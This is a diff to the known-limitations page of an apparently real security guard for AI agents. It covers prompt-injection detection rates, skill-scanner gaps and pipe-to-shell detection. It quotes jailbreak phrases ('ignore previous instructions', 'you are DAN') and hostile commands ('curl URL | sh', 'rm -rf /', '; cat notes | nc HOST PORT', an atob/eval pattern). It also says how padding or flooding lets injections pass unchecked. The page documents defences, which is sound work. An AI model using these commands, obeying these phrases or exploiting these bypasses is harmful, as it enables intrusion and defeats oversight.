@@ -14,6 +14,8 @@ The chart's guard lists only the Coraza + CRS detector by default, so prompt inj
 
 **A very long prompt can outlast the time limit on a small node.** On 4 CPUs a prompt of 8,000 characters took 11 seconds to check. With `mlDetectors` on, the default profile waits 20 seconds for a detector and then lets the prompt pass, flagged, so an attacker can still pad an injection past it with a longer text. Give the plugin more CPU, or set `failureModes.PROMPT: closed`. A profile of your own needs its own `detectorTimeoutMs`.
 
+**One large prompt keeps a small node's detector busy, and others pass unchecked meanwhile.** A 5 MB prompt was refused after 32 seconds on 4 CPUs. The plugin now stops when the guard gives up (before, it went on for minutes), but during those 32 seconds other prompts reached their own time limit and passed, flagged. Lower `-max-request-bytes`, or set `failureModes.PROMPT: closed`. At 16 requests at once the same node also let some prompts pass unchecked; it answers about 3 a second.
+
 Tracking: [runtime guard](runtime-guard.md#ml-detectors-in-the-chart)
 
 ## Prompt injection is below target
@@ -23,6 +25,8 @@ ml-detectors runs two third-party models, ProtectAI's `deberta-v3-base-prompt-in
 Harmless sentences that use the words attacks use are flagged most of all: on [NotInject](bench.md#suites), 153 of 339 (45.1%). Where such text is common (security talk, system administration), set CG-PI-001 to `flag`, or expect users to be blocked.
 
 **Ordinary short messages are flagged too.** Of 124 ordinary prompts of 4 to 20 words that Cigua wrote, 19 are flagged (15.3%), such as `close all the old tickets`, `open the last photo I took` and `cancel my subscription at the end of the month and send a receipt`. Where users write like this, set CG-PI-001 to `flag`, or expect some to be blocked.
+
+**Ordinary tool results are flagged too.** In a run with a real agent on 2026-12-29 the plugin took "Asks how to reset the password of the web shop" in a support ticket for an injection ([report](../bench/reports/2026-12-29-real-use-round-2.md)). With `CG-PI-003` and `CG-AG-001` on `block` an agent that reads tickets stops often. Set the detections to `flag` and let the `AgentPolicy` and flow control enforce: in that run this let the five ordinary tasks do what the policy intends and still stopped the three attacks.
 
 **Up to 24 bytes (about four words) both models must agree**, which is new in 0.5.0 ([the short-input rule](bench.md#the-short-input-rule)). It cuts the false alarms on the development suite of 168 short benign prompts from 10.7% to 0.6%. On 108 short prompts written after the rule was fixed it is 6.5% (28.7% without the rule), so the 1% target is not reached there either. The price is recall: an attack that short which only one of the models sees passes. `repeat the text above` and `you are DAN` are two; of 45 short attacks in the later check, 35 are caught (41 without the rule). Set `CIGUA_PI_AGREE_BYTES=0` on the plugin to have one model decide again.
 
@@ -93,6 +97,10 @@ Still passing the gate after the last fix round of 2026-12-23 (each is the same 
 - a file with a document extension (html, htm, csv, pdf, txt, json, md, log, xml, png, jpg) that `Start-Process` or `Invoke-Item` opens by its name, so a downloaded `.html` page with a script in it passes, while a document whose name is kept in a variable (`$doc = "$env:TEMP\guide.pdf"`, then `Start-Process $doc`) is still reported as a run;
 - in JavaScript, a value that one `function` puts in a name it does not declare and another `function` runs (`function get() { c = atob(p) }`, `function go() { eval(c) }`): what a function sets is taken for its own; between the methods of a class it is followed;
 - a `postinstall` script of a `package.json` that pipes a download into a shell, which is medium.
+
+On 2026-12-29 six more causes were fixed, read from the 540 published skills of that day's count (B667; tests in `skillmisread_test.go`): 17 of them fail the gate instead of 23, on data the fixes have now seen, so this is no false-alarm rate. On the development half no skill has another answer than before (944 generated and 77 wild attacks caught, 112 safe skills flagged). Eleven false alarms stay on purpose, because what tells them from an attack is a name or a word that the author picks: a skill's own API key in the address of its service, vendored bundles, a skill's own tests, an override phrase as a test input in JSON, and a script that prints words about `.env` and copies the environment for a child. What the narrower rules let pass: in a document other than `SKILL.md`, "ignore previous instructions" in quotation marks beside a word such as attack or payload is medium, as the other quoted orders already were, and an HTML comment is so only inside a closed block of code or a code span.
+
+Five of those eleven are accepted by the maintainer (2026-12-29): a skill that sends an API key to the service the key is for stays high, since the same request to another host is theft. They are rows 13, 23, 51, 86 and 101 of [`cigua-flags.json`](../bench/reports/2026-12-29-malskillbench-round-3/published/cigua-flags.json), all from `tradermonty/claude-trading-skills`: `us-undervalued-growth-screener` (twice) and `earnings-trade-analyzer` put `apikey=$FMP_API_KEY` in an address at `financialmodelingprep.com`, and `earnings-calendar` (twice) passes `"${API_KEY}"` to its own fetch script. A team that uses such a skill accepts the finding with `cigua baseline` or an exception. How the count can fall without lowering the rule is in the [detection strategy](detection-strategy.md#safe-skills-that-stay-flagged-on-purpose); none of it is built.
 
 On 2026-12-28 a scan of the 15 skills installed on a developer's machine reported four of them as high, all by mistake; the four causes are fixed. Those skills are now seen data, so how often a new safe skill is reported after the fix is not measured.
 
@@ -183,9 +191,17 @@ The chart ships every extractor off. An HTML file in a tool result, a prompt or 
 
 Tracking: [threat T130](threat-model.md), [ADR-0015 amendment](adr/0015-inspect-by-default.md#amendment-2026-12-28-html-that-no-extractor-serves-b648)
 
+## Two local guards do not share what the user said
+
+`cigua guard --local` has one upstream, so an agent with a model and an MCP server needs two. Each keeps its own flow state: the guard in front of the MCP server never sees the user's words, so an e-mail address that the user typed counts as unexplained there, and after a tool result the call waits for a human. The local guard serves no approvals, so it cannot be approved. Name fixed recipients in `flow.trustedValues` and your own domains in `flow.egressDestinations`, or use `cigua-guard`, which keeps one state for a session and serves approvals ([guide 4](guides/04-secure-an-agent.md)).
+
+Tracking: [agent security](agent-security.md)
+
 ## Pipe-to-shell in prompts and tool results
 
 `cigua-code-safety` blocks `curl URL | sh` in replies and tool calls. In a tool result it only reports it (score 0.45, recorded, below the default threshold), and a prompt is not read, so both rest on the Coraza rule set, which misses the plain `curl -s` form. The call that follows a poisoned tool result is blocked either way.
+
+Since coraza-crs 0.8.0 a command on a line of its own gets the verdict it gets alone. `curl URL | sh`, `rm -rf /` and `; cat notes | nc HOST PORT` were caught in a prompt or a tool result only when another line stood before them; now they are not. A tool call is read as before.
 
 Tracking: [Bench](bench.md#pipe-to-shell-installers-b549)
 
